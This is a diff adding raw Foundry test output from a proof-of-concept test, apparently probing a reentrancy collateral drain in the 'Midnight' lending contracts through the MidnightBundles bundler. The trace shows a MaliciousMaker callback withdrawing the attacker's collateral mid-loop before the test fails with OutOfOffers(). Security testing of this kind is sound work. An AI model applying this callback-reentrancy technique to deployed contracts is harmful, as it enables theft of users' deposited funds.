+    │   ├─ [228677] Midnight::take(Offer({ market: Market({ loanToken: 0xc7183455a4C133Ae270771860664b6B7ec320bB1, collateralParams: [CollateralParams({ token: 0xa0Cb889707d426A7A386870A03bc70d1b0697598, lltv: 770000000000000000 [7.7e17], maxLif: 1061007957559681697 [1.061e18], oracle: 0xA4AD4f68d0b91CFD19687c881e50f3A00242828c })], maturity: 2001, rcfThreshold: 0, enterGate: 0x0000000000000000000000000000000000000000, liquidatorGate: 0x0000000000000000000000000000000000000000 }), buy: true, maker: 0x15cF58144EF33af1e14b5208015d11F9143E27b9, start: 0, expiry: 115792089237316195423570985008687907853269984665640564039457584007913129639935 [1.157e77], tick: 5820, group: 0x0000000000000000000000000000000000000000000000000000000000000001, callback: 0x15cF58144EF33af1e14b5208015d11F9143E27b9, callbackData: 0x, receiverIfMakerIsSeller: 0x0000000000000000000000000000000000000000, ratifier: 0x5991A2dF15A8F6A256D3Ec51E99254Cd3fb576A9, reduceOnly: false, maxUnits: 1000000000000000000 [1e18], maxAssets: 0 }), 0x, 1000000000000000000 [1e18], attacker: [0x9dF0C6b0066D5317aA5b38B36850548DaCCa6B4e], MidnightBundles: [0xD6BbDE9174b1CdAa358d2Cf4D57D1a9F7178FBfF], 0x0000000000000000000000000000000000000000, 0x)
+    │   │   ├─ [2777] DummyRatifier::isRatified(Offer({ market: Market({ loanToken: 0xc7183455a4C133Ae270771860664b6B7ec320bB1, collateralParams: [CollateralParams({ token: 0xa0Cb889707d426A7A386870A03bc70d1b0697598, lltv: 770000000000000000 [7.7e17], maxLif: 1061007957559681697 [1.061e18], oracle: 0xA4AD4f68d0b91CFD19687c881e50f3A00242828c })], maturity: 2001, rcfThreshold: 0, enterGate: 0x0000000000000000000000000000000000000000, liquidatorGate: 0x0000000000000000000000000000000000000000 }), buy: true, maker: 0x15cF58144EF33af1e14b5208015d11F9143E27b9, start: 0, expiry: 115792089237316195423570985008687907853269984665640564039457584007913129639935 [1.157e77], tick: 5820, group: 0x0000000000000000000000000000000000000000000000000000000000000001, callback: 0x15cF58144EF33af1e14b5208015d11F9143E27b9, callbackData: 0x, receiverIfMakerIsSeller: 0x0000000000000000000000000000000000000000, ratifier: 0x5991A2dF15A8F6A256D3Ec51E99254Cd3fb576A9, reduceOnly: false, maxUnits: 1000000000000000000 [1e18], maxAssets: 0 }), 0x) [staticcall]
+    │   │   │   └─ ← [Return] 0x7f87788ea698181ea4d28d1576d0ba4fc92c0dbe5bf75b43692af2ce91dbaea2
+    │   │   ├─ emit UpdatePosition(id_: 0x3ec54572112fa88da857be10fe29486de8db6f4ac1b1ca7b56f61c0a44e4b214, user: MaliciousMaker: [0x15cF58144EF33af1e14b5208015d11F9143E27b9], creditDecrease: 0, pendingFeeDecrease: 0, accruedFee: 0)
+    │   │   ├─ emit Take(caller: MidnightBundles: [0xD6BbDE9174b1CdAa358d2Cf4D57D1a9F7178FBfF], id_: 0x3ec54572112fa88da857be10fe29486de8db6f4ac1b1ca7b56f61c0a44e4b214, units: 1000000000000000000 [1e18], taker: attacker: [0x9dF0C6b0066D5317aA5b38B36850548DaCCa6B4e], maker: MaliciousMaker: [0x15cF58144EF33af1e14b5208015d11F9143E27b9], offerIsBuy: true, group: 0x0000000000000000000000000000000000000000000000000000000000000001, buyerAssets: 1000000000000000000 [1e18], sellerAssets: 1000000000000000000 [1e18], consumed: 1000000000000000000 [1e18], buyerPendingFeeIncrease: 0, sellerPendingFeeDecrease: 0, buyerCreditIncrease: 1000000000000000000 [1e18], sellerCreditDecrease: 0, receiver: MidnightBundles: [0xD6BbDE9174b1CdAa358d2Cf4D57D1a9F7178FBfF], payer: MaliciousMaker: [0x15cF58144EF33af1e14b5208015d11F9143E27b9])
+    │   │   ├─ [65590] MaliciousMaker::onBuy(0x3ec54572112fa88da857be10fe29486de8db6f4ac1b1ca7b56f61c0a44e4b214, Market({ loanToken: 0xc7183455a4C133Ae270771860664b6B7ec320bB1, collateralParams: [CollateralParams({ token: 0xa0Cb889707d426A7A386870A03bc70d1b0697598, lltv: 770000000000000000 [7.7e17], maxLif: 1061007957559681697 [1.061e18], oracle: 0xA4AD4f68d0b91CFD19687c881e50f3A00242828c })], maturity: 2001, rcfThreshold: 0, enterGate: 0x0000000000000000000000000000000000000000, liquidatorGate: 0x0000000000000000000000000000000000000000 }), 1000000000000000000 [1e18], 1000000000000000000 [1e18], 0, MaliciousMaker: [0x15cF58144EF33af1e14b5208015d11F9143E27b9], 0x)
+    │   │   │   ├─ [1749] Midnight::collateral(0x3ec54572112fa88da857be10fe29486de8db6f4ac1b1ca7b56f61c0a44e4b214, attacker: [0x9dF0C6b0066D5317aA5b38B36850548DaCCa6B4e], 0) [staticcall]
+    │   │   │   │   └─ ← [Return] 5000000000000000000 [5e18]
+    │   │   │   ├─ [38438] Midnight::withdrawCollateral(Market({ loanToken: 0xc7183455a4C133Ae270771860664b6B7ec320bB1, collateralParams: [CollateralParams({ token: 0xa0Cb889707d426A7A386870A03bc70d1b0697598, lltv: 770000000000000000 [7.7e17], maxLif: 1061007957559681697 [1.061e18], oracle: 0xA4AD4f68d0b91CFD19687c881e50f3A00242828c })], maturity: 2001, rcfThreshold: 0, enterGate: 0x0000000000000000000000000000000000000000, liquidatorGate: 0x0000000000000000000000000000000000000000 }), 0, 2500000000000000000 [2.5e18], attacker: [0x9dF0C6b0066D5317aA5b38B36850548DaCCa6B4e], MaliciousMaker: [0x15cF58144EF33af1e14b5208015d11F9143E27b9])
+    │   │   │   │   ├─ [2263] Oracle::price() [staticcall]
+    │   │   │   │   │   └─ ← [Return] 1000000000000000000000000000000000000 [1e36]
+    │   │   │   │   ├─ emit WithdrawCollateral(caller: MaliciousMaker: [0x15cF58144EF33af1e14b5208015d11F9143E27b9], id_: 0x3ec54572112fa88da857be10fe29486de8db6f4ac1b1ca7b56f61c0a44e4b214, collateral: ERC20Permit: [0xa0Cb889707d426A7A386870A03bc70d1b0697598], assets: 2500000000000000000 [2.5e18], onBehalf: attacker: [0x9dF0C6b0066D5317aA5b38B36850548DaCCa6B4e], receiver: MaliciousMaker: [0x15cF58144EF33af1e14b5208015d11F9143E27b9])
+    │   │   │   │   ├─ [23214] ERC20Permit::transfer(MaliciousMaker: [0x15cF58144EF33af1e14b5208015d11F9143E27b9], 2500000000000000000 [2.5e18])
+    │   │   │   │   │   └─ ← [Return] true
+    │   │   │   │   └─ ← [Stop]
+    │   │   │   └─ ← [Return] 0x7f87788ea698181ea4d28d1576d0ba4fc92c0dbe5bf75b43692af2ce91dbaea2
+    │   │   ├─ [3948] ERC20Permit::transferFrom(MaliciousMaker: [0x15cF58144EF33af1e14b5208015d11F9143E27b9], Midnight: [0x5615dEB798BB3E4dFa0139dFa1b3D433Cc23b72f], 0)
+    │   │   │   └─ ← [Return] true
+    │   │   ├─ [23848] ERC20Permit::transferFrom(MaliciousMaker: [0x15cF58144EF33af1e14b5208015d11F9143E27b9], MidnightBundles: [0xD6BbDE9174b1CdAa358d2Cf4D57D1a9F7178FBfF], 1000000000000000000 [1e18])
+    │   │   │   └─ ← [Return] true
+    │   │   ├─ [263] Oracle::price() [staticcall]
+    │   │   │   └─ ← [Return] 1000000000000000000000000000000000000 [1e36]
+    │   │   └─ ← [Return] 1000000000000000000 [1e18], 1000000000000000000 [1e18]
+    │   ├─ [3263] Midnight::toId(Market({ loanToken: 0xc7183455a4C133Ae270771860664b6B7ec320bB1, collateralParams: [CollateralParams({ token: 0xa0Cb889707d426A7A386870A03bc70d1b0697598, lltv: 770000000000000000 [7.7e17], maxLif: 1061007957559681697 [1.061e18], oracle: 0xA4AD4f68d0b91CFD19687c881e50f3A00242828c })], maturity: 2001, rcfThreshold: 0, enterGate: 0x0000000000000000000000000000000000000000, liquidatorGate: 0x0000000000000000000000000000000000000000 })) [staticcall]
+    │   │   └─ ← [Return] 0x3ec54572112fa88da857be10fe29486de8db6f4ac1b1ca7b56f61c0a44e4b214
+    │   ├─ [1568] Midnight::consumed(MaliciousMaker: [0x15cF58144EF33af1e14b5208015d11F9143E27b9], 0x0000000000000000000000000000000000000000000000000000000000000001) [staticcall]
+    │   │   └─ ← [Return] 1000000000000000000 [1e18]
+    │   ├─ [45116] Midnight::take(Offer({ market: Market({ loanToken: 0xc7183455a4C133Ae270771860664b6B7ec320bB1, collateralParams: [CollateralParams({ token: 0xa0Cb889707d426A7A386870A03bc70d1b0697598, lltv: 770000000000000000 [7.7e17], maxLif: 1061007957559681697 [1.061e18], oracle: 0xA4AD4f68d0b91CFD19687c881e50f3A00242828c })], maturity: 2001, rcfThreshold: 0, enterGate: 0x0000000000000000000000000000000000000000, liquidatorGate: 0x0000000000000000000000000000000000000000 }), buy: true, maker: 0x15cF58144EF33af1e14b5208015d11F9143E27b9, start: 0, expiry: 115792089237316195423570985008687907853269984665640564039457584007913129639935 [1.157e77], tick: 5820, group: 0x0000000000000000000000000000000000000000000000000000000000000001, callback: 0x15cF58144EF33af1e14b5208015d11F9143E27b9, callbackData: 0x, receiverIfMakerIsSeller: 0x0000000000000000000000000000000000000000, ratifier: 0x5991A2dF15A8F6A256D3Ec51E99254Cd3fb576A9, reduceOnly: false, maxUnits: 1000000000000000000 [1e18], maxAssets: 0 }), 0x, 0, attacker: [0x9dF0C6b0066D5317aA5b38B36850548DaCCa6B4e], MidnightBundles: [0xD6BbDE9174b1CdAa358d2Cf4D57D1a9F7178FBfF], 0x0000000000000000000000000000000000000000, 0x)
+    │   │   ├─ [2777] DummyRatifier::isRatified(Offer({ market: Market({ loanToken: 0xc7183455a4C133Ae270771860664b6B7ec320bB1, collateralParams: [CollateralParams({ token: 0xa0Cb889707d426A7A386870A03bc70d1b0697598, lltv: 770000000000000000 [7.7e17], maxLif: 1061007957559681697 [1.061e18], oracle: 0xA4AD4f68d0b91CFD19687c881e50f3A00242828c })], maturity: 2001, rcfThreshold: 0, enterGate: 0x0000000000000000000000000000000000000000, liquidatorGate: 0x0000000000000000000000000000000000000000 }), buy: true, maker: 0x15cF58144EF33af1e14b5208015d11F9143E27b9, start: 0, expiry: 115792089237316195423570985008687907853269984665640564039457584007913129639935 [1.157e77], tick: 5820, group: 0x0000000000000000000000000000000000000000000000000000000000000001, callback: 0x15cF58144EF33af1e14b5208015d11F9143E27b9, callbackData: 0x, receiverIfMakerIsSeller: 0x0000000000000000000000000000000000000000, ratifier: 0x5991A2dF15A8F6A256D3Ec51E99254Cd3fb576A9, reduceOnly: false, maxUnits: 1000000000000000000 [1e18], maxAssets: 0 }), 0x) [staticcall]
+    │   │   │   └─ ← [Return] 0x7f87788ea698181ea4d28d1576d0ba4fc92c0dbe5bf75b43692af2ce91dbaea2
+    │   │   ├─ emit UpdatePosition(id_: 0x3ec54572112fa88da857be10fe29486de8db6f4ac1b1ca7b56f61c0a44e4b214, user: MaliciousMaker: [0x15cF58144EF33af1e14b5208015d11F9143E27b9], creditDecrease: 0, pendingFeeDecrease: 0, accruedFee: 0)
+    │   │   ├─ emit Take(caller: MidnightBundles: [0xD6BbDE9174b1CdAa358d2Cf4D57D1a9F7178FBfF], id_: 0x3ec54572112fa88da857be10fe29486de8db6f4ac1b1ca7b56f61c0a44e4b214, units: 0, taker: attacker: [0x9dF0C6b0066D5317aA5b38B36850548DaCCa6B4e], maker: MaliciousMaker: [0x15cF58144EF33af1e14b5208015d11F9143E27b9], offerIsBuy: true, group: 0x0000000000000000000000000000000000000000000000000000000000000001, buyerAssets: 0, sellerAssets: 0, consumed: 1000000000000000000 [1e18], buyerPendingFeeIncrease: 0, sellerPendingFeeDecrease: 0, buyerCreditIncrease: 0, sellerCreditDecrease: 0, receiver: MidnightBundles: [0xD6BbDE9174b1CdAa358d2Cf4D57D1a9F7178FBfF], payer: MaliciousMaker: [0x15cF58144EF33af1e14b5208015d11F9143E27b9])
+    │   │   ├─ [1796] MaliciousMaker::onBuy(0x3ec54572112fa88da857be10fe29486de8db6f4ac1b1ca7b56f61c0a44e4b214, Market({ loanToken: 0xc7183455a4C133Ae270771860664b6B7ec320bB1, collateralParams: [CollateralParams({ token: 0xa0Cb889707d426A7A386870A03bc70d1b0697598, lltv: 770000000000000000 [7.7e17], maxLif: 1061007957559681697 [1.061e18], oracle: 0xA4AD4f68d0b91CFD19687c881e50f3A00242828c })], maturity: 2001, rcfThreshold: 0, enterGate: 0x0000000000000000000000000000000000000000, liquidatorGate: 0x0000000000000000000000000000000000000000 }), 0, 0, 0, MaliciousMaker: [0x15cF58144EF33af1e14b5208015d11F9143E27b9], 0x)
+    │   │   │   └─ ← [Return] 0x7f87788ea698181ea4d28d1576d0ba4fc92c0dbe5bf75b43692af2ce91dbaea2
+    │   │   ├─ [1948] ERC20Permit::transferFrom(MaliciousMaker: [0x15cF58144EF33af1e14b5208015d11F9143E27b9], Midnight: [0x5615dEB798BB3E4dFa0139dFa1b3D433Cc23b72f], 0)
+    │   │   │   └─ ← [Return] true
+    │   │   ├─ [1948] ERC20Permit::transferFrom(MaliciousMaker: [0x15cF58144EF33af1e14b5208015d11F9143E27b9], MidnightBundles: [0xD6BbDE9174b1CdAa358d2Cf4D57D1a9F7178FBfF], 0)
+    │   │   │   └─ ← [Return] true
+    │   │   ├─ [263] Oracle::price() [staticcall]
+    │   │   │   └─ ← [Return] 1000000000000000000000000000000000000 [1e36]
+    │   │   └─ ← [Return] 0, 0
+    │   └─ ← [Revert] OutOfOffers()
+    └─ ← [Revert] OutOfOffers()
+
+Backtrace:
+  at MidnightBundles.supplyCollateralAndSellWithUnitsTarget
+  at BundlerReentrancyPOC.testPOC_bundlerCollateralDrainMidLoop
+
+Suite result: FAILED. 0 passed; 1 failed; 0 skipped; finished in 3.52ms (1.51ms CPU time)
+
+Ran 1 test suite in 21.43ms (3.52ms CPU time): 0 tests passed, 1 failed, 0 skipped (1 total tests)
+
+Failing tests:
+Encountered 1 failing test in test/BundlerReentrancyPOC.t.sol:BundlerReentrancyPOC
+[FAIL: OutOfOffers()] testPOC_bundlerCollateralDrainMidLoop() (gas: 1377829)
+
+Encountered a total of 1 failing tests, 0 tests succeeded
+
+Tip: Run `forge test --rerun` to retry only the 1 failed test
